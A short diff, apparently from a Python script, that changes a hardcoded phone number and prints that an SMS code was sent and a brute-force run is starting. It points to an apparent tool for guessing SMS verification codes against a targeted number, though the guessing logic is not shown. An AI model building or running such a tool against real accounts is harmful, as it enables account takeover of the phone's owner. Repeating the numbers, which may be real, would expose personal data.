@@ -278,7 +278,7 @@ def main():
         print("[*] uvloop no instalado "
               "(opcional: pip install uvloop)")
 
-    phone = "56795360"
+    phone = "58861408"
     ct = reserve(phone)
     print(f"SMS enviado a 53{phone}. Iniciando fuerza bruta...")
 
